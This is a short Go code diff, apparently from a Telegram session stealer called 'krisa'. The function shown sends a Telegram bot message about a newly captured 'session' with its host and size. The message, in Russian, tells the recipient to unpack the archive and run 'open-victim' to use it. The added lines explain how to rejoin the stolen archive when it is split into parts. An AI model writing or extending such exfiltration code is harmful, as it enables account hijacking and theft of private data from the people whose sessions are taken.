@@ -119,6 +119,10 @@ func sendSummary(c Config, size int64) {
 	text := fmt.Sprintf("krisa: новая сессия\nrid: %s\nhost: %s\nsize: %.1f MiB\n\n"+
 		"Распакуй архив и запусти open-victim (Linux) или open-victim.cmd (Windows). "+
 		"Свой tdata не трогается.", c.RID, c.Host, float64(size)/1048576)
+	if size > MaxPart {
+		text += "\n\nФайл придёт частями .partNNN. Собери их по порядку: " +
+			"Linux: cat *.part* > archive.zip; Windows: copy /b part001+part002+... archive.zip"
+	}
 	fields := map[string]string{"chat_id": c.Chat, "text": text, "disable_notification": "true"}
 	_, _ = callAPI(c, "sendMessage", nil, "summary", fields)
 }
